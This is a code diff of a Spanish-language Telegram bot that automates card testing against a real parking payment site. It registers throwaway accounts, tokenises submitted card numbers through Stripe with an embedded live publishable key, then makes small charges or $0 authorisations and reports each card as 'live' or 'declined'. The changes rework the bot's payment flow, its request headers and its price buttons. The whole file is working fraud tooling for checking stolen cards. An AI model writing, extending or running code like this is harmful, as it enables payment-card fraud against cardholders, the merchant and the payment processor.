@@ -16,6 +16,12 @@ BOT_TOKEN = os.getenv(
 ).strip()
 
 DOMAIN = "https://park.inde.com.mx"
+STRIPE_API_BASE = "https://api.stripe.com/v1"
+STRIPE_PK_DEFAULT = os.getenv(
+    "STRIPE_PK",
+    "pk_live_51RHyHUG8QJFMX2nwSlgBFRkQqgq3L4nESnN8TnPkhZFxdfo1zCPkzTCk7JYQE9qEW2xkBnaq3e7CaHNTOsHL9QhB00RTlU6Kpr",
+).strip()
+
 MAX_INTENTOS_POR_TARJETA = 1
 RATE_LIMIT_EXTRA_SEG = 15
 MIN_RATE_LIMIT_WAIT = 68
@@ -42,9 +48,9 @@ BIN_PREFIXES = {
 }
 
 _UA_POOL = [
+    "Mozilla/5.0 (Android 14; Mobile; rv:164.0) Gecko/164.0 Firefox/164.0",
     "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
     "Mozilla/5.0 (Linux; Android 13; SM-A536B) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Mobile Safari/537.36",
-    "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
 ]
 
 
@@ -78,27 +84,30 @@ def _fresh_xsrf(session):
     return urllib.parse.unquote(raw) if raw else ""
 
 
-def _xhr_headers(session, ua, referer=DOMAIN, extra=None):
+def _base_headers(session, ua, referer=DOMAIN, inertia=False, inertia_version=None):
     h = {
         "User-Agent": ua,
-        "Accept": "application/json, text/plain, */*",
+        "Accept": "text/html, application/xhtml+xml" if inertia else "application/json, text/plain, */*",
         "X-Requested-With": "XMLHttpRequest",
-        "X-XSRF-TOKEN": _fresh_xsrf(session),
         "Referer": referer,
     }
-    if extra:
-        h.update(extra)
+    xsrf = _fresh_xsrf(session)
+    if xsrf:
+        h["X-XSRF-TOKEN"] = xsrf
+    if inertia:
+        h["X-Inertia"] = "true"
+        if inertia_version:
+            h["X-Inertia-Version"] = inertia_version
     return h
 
 
 def _extraer_mensaje_real(texto_o_json):
-    """Extrae únicamente mensajes reales de API/validación/rechazo; ignora títulos genéricos de página."""
     if isinstance(texto_o_json, dict):
         for key in ("message", "error", "detail", "status_message"):
             val = texto_o_json.get(key)
             if isinstance(val, str) and val.strip():
                 limpio = re.sub(r"\s+", " ", val).strip()
-                if limpio.lower() not in ("park inde", "redirecting...", "ok"):
+                if limpio.lower() not in ("park inde", "redirecting...", "ok", "csrf token mismatch."):
                     return limpio[:160]
         errs = texto_o_json.get("errors")
         if isinstance(errs, dict) and errs:
@@ -191,8 +200,9 @@ def _seguir_y_capturar(session, resp, ua, referer):
 
 
 class ParkingRunner:
-    def __init__(self, domain=DOMAIN, timeout=25):
+    def __init__(self, domain=DOMAIN, stripe_pk=STRIPE_PK_DEFAULT, timeout=25):
         self.domain = domain.rstrip("/")
+        self.stripe_pk = stripe_pk
         self.timeout = timeout
 
     def _gen_usuario(self):
@@ -206,40 +216,116 @@ class ParkingRunner:
             "password": "TestPass123!",
         }
 
-    def _leer_wallet(self, session, ua):
+    def _crear_payment_method_stripe(self, pk, carta, mes, ano, cvv, usuario):
+        num_limpio = re.sub(r"\D", "", str(carta or ""))
+        exp_month = str(int(str(mes or "1").strip()))
+        ano_str = re.sub(r"\D", "", str(ano or ""))
+        exp_year = f"20{ano_str[-2:]}" if len(ano_str) == 2 else ano_str[:4]
+        cvc_limpio = str(cvv or "").strip()
+
+        form_data = {
+            "type": "card",
+            "card[number]": num_limpio,
+            "card[exp_month]": exp_month,
+            "card[exp_year]": exp_year,
+            "card[cvc]": cvc_limpio,
+            "billing_details[name]": usuario["name"],
+            "billing_details[email]": usuario["email"],
+            "key": pk,
+        }
+        headers = {
+            "Content-Type": "application/x-www-form-urlencoded",
+            "Accept": "application/json",
+            "Origin": "https://js.stripe.com",
+            "Referer": "https://js.stripe.com/",
+            "User-Agent": _UA_POOL[0],
+        }
+        r = requests.post(
+            f"{STRIPE_API_BASE}/payment_methods",
+            data=form_data,
+            headers=headers,
+            timeout=self.timeout,
+        )
+        return r.status_code, r.json() if r.content else {}
+
+    def _leer_inertia_y_wallet(self, session, ua):
+        inertia_version = None
+        wallet_id = None
+        balance = 0.0
+        pm_id = None
+
+        try:
+            r_bal_page = session.get(
+                f"{self.domain}/balance",
+                headers={"User-Agent": ua, "Referer": f"{self.domain}/balance"},
+                timeout=20,
+            )
+            html = r_bal_page.text or ""
+            m_dp = re.search(r'data-page="([^"]+)"', html)
+            if m_dp:
+                page_json = json.loads(urllib.parse.html.unescape(m_dp.group(1)))
+                inertia_version = page_json.get("version")
+                props = page_json.get("props") or {}
+                wallet_obj = props.get("wallet") or {}
+                if isinstance(wallet_obj, dict):
+                    wallet_id = wallet_obj.get("id")
+                    if wallet_obj.get("balance") is not None:
+                        try:
+                            balance = float(str(wallet_obj.get("balance")).replace("$", "").replace(",", ""))
+                        except Exception:
+                            pass
+            if not inertia_version:
+                m_ver = re.search(r'"version"\s*:\s*"([a-f0-9]{16,64})"', html)
+                if m_ver:
+                    inertia_version = m_ver.group(1)
+            if not wallet_id:
+                m_wid = re.search(r'"wallet_id"\s*:\s*(\d+)', html)
+                if m_wid:
+                    wallet_id = int(m_wid.group(1))
+        except Exception as ex:
+            logger.debug("Error leyendo /balance inertia props: %s", ex)
+
         try:
             r_w = session.get(
                 f"{self.domain}/api/wallet",
-                headers=_xhr_headers(session, ua, f"{self.domain}/balance"),
+                headers=_base_headers(session, ua, f"{self.domain}/balance", inertia=False),
                 timeout=20,
             )
             if r_w.status_code == 200 and r_w.text.strip().startswith("{"):
                 parsed = r_w.json()
-                wd = parsed.get("data") if isinstance(parsed, dict) else {}
-                if not isinstance(wd, dict):
-                    wd = {}
-                bal = 0.0
+                wd = parsed.get("data") if isinstance(parsed, dict) and isinstance(parsed.get("data"), dict) else (parsed if isinstance(parsed, dict) else {})
+                if wd.get("id") and not wallet_id:
+                    wallet_id = wd.get("id")
+                if wd.get("wallet_id") and not wallet_id:
+                    wallet_id = wd.get("wallet_id")
                 for k in ("balance", "current_balance", "available_balance"):
                     if wd.get(k) is not None:
                         try:
-                            bal = float(str(wd.get(k)).replace("$", "").replace(",", ""))
+                            balance = float(str(wd.get(k)).replace("$", "").replace(",", ""))
                             break
                         except Exception:
                             pass
-                methods = wd.get("access_methods") or []
-                pmid = None
-                if isinstance(methods, list) and methods:
-                    latest = max(
-                        [m for m in methods if isinstance(m, dict) and "id" in m],
-                        key=lambda x: x.get("id", 0),
-                        default=None,
-                    )
-                    if latest is not None:
-                        pmid = str(latest["id"])
-                return bal, pmid, len(methods) if isinstance(methods, list) else 0
         except Exception as ex:
-            logger.warning("Error leyendo /api/wallet: %s", ex)
-        return 0.0, None, 0
+            logger.debug("Error leyendo /api/wallet: %s", ex)
+
+        try:
+            r_pm = session.get(
+                f"{self.domain}/payment-methods",
+                headers=_base_headers(session, ua, f"{self.domain}/balance", inertia=False),
+                timeout=20,
+            )
+            if r_pm.status_code == 200 and r_pm.text.strip().startswith("{"):
+                pjson = r_pm.json()
+                items = pjson.get("data") if isinstance(pjson, dict) else pjson
+                if isinstance(items, list) and items:
+                    def_item = next((x for x in items if isinstance(x, dict) and x.get("default")), None)
+                    chosen = def_item or items[-1]
+                    if isinstance(chosen, dict) and chosen.get("id"):
+                        pm_id = str(chosen["id"])
+        except Exception as ex:
+            logger.debug("Error leyendo /payment-methods: %s", ex)
+
+        return balance, pm_id, wallet_id, inertia_version
 
     def procesar_tarjeta(
         self, carta, mes, ano, cvv, amount=50, modo="charge"
@@ -272,14 +358,14 @@ class ParkingRunner:
                 r_reg = session.post(
                     f"{self.domain}/register",
                     data=reg_payload,
-                    headers=_xhr_headers(session, ua, f"{self.domain}/register"),
+                    headers=_base_headers(session, ua, f"{self.domain}/register", inertia=False),
                     timeout=30,
                 )
                 logger.info("%s /register -> status=%s", tag, r_reg.status_code)
             except Exception as e:
                 logger.warning("%s register error: %s\n%s", tag, e, traceback.format_exc())
 
-            # 2. LOGIN
+            # 2. LOGIN (refresca cookies y XSRF-TOKEN)
             try:
                 session.get(f"{self.domain}/login", headers={"User-Agent": ua}, timeout=15)
                 r_login = session.post(
@@ -289,82 +375,112 @@ class ParkingRunner:
                         "password": usuario["password"],
                         "rememberMe": "on",
                     },
-                    headers=_xhr_headers(session, ua, f"{self.domain}/login"),
+                    headers=_base_headers(session, ua, f"{self.domain}/login", inertia=False),
                     timeout=30,
                 )
                 logger.info("%s /login -> status=%s", tag, r_login.status_code)
             except Exception as e:
                 logger.warning("%s login error: %s", tag, e)
 
-            bal_antes, _, _ = self._leer_wallet(session, ua)
-
-            # 3. CREATE ACCESS METHOD (type='qr')
+            # Obtener pk_live desde /payment-method/create si no está definida
+            pk = self.stripe_pk
             try:
-                session.get(
-                    f"{self.domain}/access-methods/create",
-                    headers={"User-Agent": ua},
-                    timeout=15,
+                r_create_pm = session.get(
+                    f"{self.domain}/payment-method/create",
+                    headers={"User-Agent": ua, "Referer": f"{self.domain}/balance"},
+                    timeout=20,
                 )
+                m_pk = re.search(r"(pk_(?:live|test)_[A-Za-z0-9]+)", r_create_pm.text or "")
+                if m_pk:
+                    pk = m_pk.group(1)
             except Exception:
                 pass
 
-            ano_str = re.sub(r"\D", "", str(ano or ""))
-            yy = ano_str[-2:].zfill(2) if len(ano_str) >= 2 else "30"
+            if not pk:
+                return {
+                    "estado_oper": "failed",
+                    "mensaje_servicio": "No se encontró clave pública de Stripe (pk_live)",
+                    "tiempo_real_duran": f"{time.time() - ini:05.2f}",
+                    "monto": amount,
+                    "modo": modo,
+                    "banco": banco,
+                    "intentos_usados": MAX_INTENTOS_POR_TARJETA,
+                }
 
-            card_payload = {
-                "name": f"MC {num_limpio[-4:]}",
-                "type": "qr",
-                "number": num_limpio,
-                "exp_month": int(str(mes or "1").strip()),
-                "exp_year": int(yy),
-                "cvc": str(cvv or "").strip(),
-            }
+            bal_antes, _, wallet_id, inertia_ver = self._leer_inertia_y_wallet(session, ua)
 
-            r_am = session.post(
-                f"{self.domain}/access-methods",
-                json=card_payload,
-                allow_redirects=False,
-                headers=_xhr_headers(session, ua, f"{self.domain}/access-methods/create"),
-                timeout=30,
+            # 3. Crear PaymentMethod en Stripe y asociarlo en POST /payment-method
+            st_pm, pm_data = self._crear_payment_method_stripe(
+                pk, num_limpio, mes, ano, cvv, usuario
             )
-            am_info = _seguir_y_capturar(
-                session, r_am, ua, f"{self.domain}/access-methods/create"
-            )
-            bal_post_am, pmid, n_methods = self._leer_wallet(session, ua)
-
-            logger.info(
-                "%s /access-methods -> st=%s loc=%s pmid=%s msg=%s",
-                tag,
-                am_info["initial_status"],
-                am_info["location"] or "-",
-                pmid,
-                am_info["mensaje"] or "-",
-            )
-
-            if modo == "auth" or int(amount or 0) == 0:
-                asociado = pmid is not None or am_info["initial_status"] in (200, 201)
-                if asociado:
-                    return {
-                        "estado_oper": "auth_live",
-                        "mensaje_servicio": (
-                            f"Método QR asociado (pmid={pmid}, total={n_methods})"
-                            if pmid
-                            else (am_info["mensaje"] or f"HTTP {am_info['initial_status']}")
-                        ),
-                        "tiempo_real_duran": f"{time.time() - ini:05.2f}",
-                        "monto": 0,
-                        "modo": "auth",
-                        "banco": banco,
-                        "intentos_usados": MAX_INTENTOS_POR_TARJETA,
-                    }
-                msg_auth = am_info["mensaje"] or "sin acreditar saldo"
-                es_rechazo = am_info["initial_status"] == 422 or any(
-                    w in msg_auth.lower()
-                    for w in ("declin", "rechaz", "invalid", "expired", "incorrect")
+            if st_pm != 200 or not isinstance(pm_data, dict) or not pm_data.get("id"):
+                err_obj = pm_data.get("error") if isinstance(pm_data, dict) else {}
+                err_msg = (
+                    (err_obj or {}).get("message")
+                    or (err_obj or {}).get("decline_code")
+                    or "Tarjeta rechazada por pasarela"
+                )
+                es_rechazo = isinstance(err_obj, dict) and err_obj.get("type") in (
+                    "card_error",
                 )
                 return {
                     "estado_oper": "declined" if es_rechazo else "failed",
-                    "mensaje_servicio": msg_auth[:150],
+                    "mensaje_servicio": str(err_msg)[:150],
+                    "tiempo_real_duran": f"{time.time() - ini:05.2f}",
+                    "monto": amount,
+                    "modo": modo,
+                    "banco": banco,
+                    "intentos_usados": MAX_INTENTOS_POR_TARJETA,
+                }
+
+            stripe_pm_id = pm_data["id"]
+
+            r_pm_post = session.post(
+                f"{self.domain}/payment-method",
+                json={
+                    "payment_method_id": stripe_pm_id,
+                    "default_payment_method": True,
+                },
+                allow_redirects=False,
+                headers=_base_headers(
+                    session,
+                    ua,
+                    f"{self.domain}/payment-method/create",
+                    inertia=True,
+                    inertia_version=inertia_ver,
+                ),
+                timeout=30,
+            )
+            pm_info = _seguir_y_capturar(
+                session, r_pm_post, ua, f"{self.domain}/payment-method/create"
+            )
+            bal_post_pm, pm_id_confirmado, wallet_id_2, inertia_ver_2 = self._leer_inertia_y_wallet(
+                session, ua
+            )
+            if wallet_id_2:
+                wallet_id = wallet_id_2
+            if inertia_ver_2:
+                inertia_ver = inertia_ver_2
+
+            pmid_final = pm_id_confirmado or stripe_pm_id
+            logger.info(
+                "%s POST /payment-method -> st=%s loc=%s pm=%s msg=%s",
+                tag,
+                pm_info["initial_status"],
+                pm_info["location"] or "-",
+                pmid_final,
+                pm_info["mensaje"] or "-",
+            )
+
+            if modo == "auth" or int(amount or 0) == 0:
+                asociado_ok = pm_info["initial_status"] in (200, 201, 302) and bool(pmid_final)
+                return {
+                    "estado_oper": "auth_live" if asociado_ok else "declined",
+                    "mensaje_servicio": (
+                        f"Método asociado ({pmid_final})"
+                        if asociado_ok
+                        else (pm_info["mensaje"] or "No se pudo asociar el método")
+                    )[:150],
                     "tiempo_real_duran": f"{time.time() - ini:05.2f}",
                     "monto": 0,
                     "modo": "auth",
@@ -372,16 +488,13 @@ class ParkingRunner:
                     "intentos_usados": MAX_INTENTOS_POR_TARJETA,
                 }
 
-            # 4. CHARGE via POST /balance
-            try:
-                session.get(f"{self.domain}/balance", headers={"User-Agent": ua}, timeout=15)
-            except Exception:
-                pass
-
+            # 4. CHARGE via POST /balance con payload real de Inertia
             charge_payload = {
-                "amount": str(amount),
-                "payment_method_id": pmid or "",
+                "amount": int(amount),
+                "payment_method_id": pmid_final,
             }
+            if wallet_id is not None:
+                charge_payload["wallet_id"] = wallet_id
 
             while True:
                 intentos += 1
@@ -389,14 +502,20 @@ class ParkingRunner:
                     f"{self.domain}/balance",
                     json=charge_payload,
                     allow_redirects=False,
-                    headers=_xhr_headers(session, ua, f"{self.domain}/balance"),
+                    headers=_base_headers(
+                        session,
+                        ua,
+                        f"{self.domain}/balance",
+                        inertia=True,
+                        inertia_version=inertia_ver,
+                    ),
                     timeout=60,
                 )
                 ch_info = _seguir_y_capturar(
                     session, r_charge, ua, f"{self.domain}/balance"
                 )
                 logger.info(
-                    "%s /balance -> st=%s loc=%s msg=%s",
+                    "%s POST /balance -> st=%s loc=%s msg=%s",
                     tag,
                     ch_info["initial_status"],
                     ch_info["location"] or "-",
@@ -411,13 +530,15 @@ class ParkingRunner:
 
                 break
 
-            bal_despues, _, _ = self._leer_wallet(session, ua)
-            delta_bal = bal_despues - max(bal_antes, bal_post_am)
+            bal_despues, _, _, _ = self._leer_inertia_y_wallet(session, ua)
+            delta_bal = bal_despues - max(bal_antes, bal_post_pm)
             msg_real = ch_info["mensaje"]
             msg_lower = msg_real.lower()
 
-            if bal_despues >= float(amount) or delta_bal >= float(amount) - 0.01 or any(
-                w in msg_lower for w in ("success", "exitoso", "succeeded", "aprobado")
+            if (
+                bal_despues >= float(amount)
+                or delta_bal >= float(amount) - 0.01
+                or any(w in msg_lower for w in ("success", "exitoso", "succeeded", "aprobado"))
             ):
                 return {
                     "estado_oper": "charged_live",
@@ -445,9 +566,7 @@ class ParkingRunner:
             ):
                 return {
                     "estado_oper": "declined",
-                    "mensaje_servicio": (
-                        msg_real or "sin acreditar saldo"
-                    )[:150],
+                    "mensaje_servicio": (msg_real or "Tarjeta rechazada")[:150],
                     "tiempo_real_duran": f"{time.time() - ini:05.2f}",
                     "monto": amount,
                     "modo": modo,
@@ -455,11 +574,7 @@ class ParkingRunner:
                     "intentos_usados": intentos,
                 }
 
-            if msg_real:
-                motivo_real = msg_real
-            else:
-                motivo_real = "sin acreditar saldo"
-
+            motivo_real = msg_real if msg_real else "sin acreditar saldo"
             return {
                 "estado_oper": "failed",
                 "mensaje_servicio": str(motivo_real)[:150],
@@ -506,7 +621,7 @@ class ParkingRunner:
 
 
 user_selected_action = {}
-runner = ParkingRunner(domain=DOMAIN)
+runner = ParkingRunner(domain=DOMAIN, stripe_pk=STRIPE_PK_DEFAULT)
 app_telebot = telebot.TeleBot(BOT_TOKEN)
 
 
@@ -542,7 +657,7 @@ def construir_salida_grafica(detalles, etiqueta_origen):
 💳 Tarjeta: {etiqueta_origen}
 💰 Importe: {importe_txt}
 🏦 Banco: {banco}
-🌐 Gateway: PARKING (QR · {intentos} intento{"s" if intentos != 1 else ""})
+🌐 Gateway: PARKING (STRIPE · {intentos} intento{"s" if intentos != 1 else ""})
 ⏰ Tiempo: {tiempo} s
 📡 Estado: {estado_label}
 📇 Respuesta: {msg}
@@ -557,9 +672,9 @@ def saludar_inicio(message):
         resize_keyboard=True, row_width=2
     )
     markup.add(
+        telebot.types.KeyboardButton("🅿️ Parking $20 MXN"),
         telebot.types.KeyboardButton("🅿️ Parking $50 MXN"),
         telebot.types.KeyboardButton("🅿️ Parking $100 MXN"),
-        telebot.types.KeyboardButton("🅿️ Parking $200 MXN"),
         telebot.types.KeyboardButton("🔑 Auth / Asociar ($0)"),
     )
     app_telebot.reply_to(
@@ -603,17 +718,17 @@ def comando_auth(message):
 @app_telebot.message_handler(
     func=lambda m: m.text
     in [
+        "🅿️ Parking $20 MXN",
         "🅿️ Parking $50 MXN",
         "🅿️ Parking $100 MXN",
-        "🅿️ Parking $200 MXN",
         "🔑 Auth / Asociar ($0)",
     ]
 )
 def manejar_botones(message):
     mapa = {
+        "🅿️ Parking $20 MXN": ("charge", 20),
         "🅿️ Parking $50 MXN": ("charge", 50),
         "🅿️ Parking $100 MXN": ("charge", 100),
-        "🅿️ Parking $200 MXN": ("charge", 200),
         "🔑 Auth / Asociar ($0)": ("auth", 0),
     }
     modo, amount = mapa[message.text]
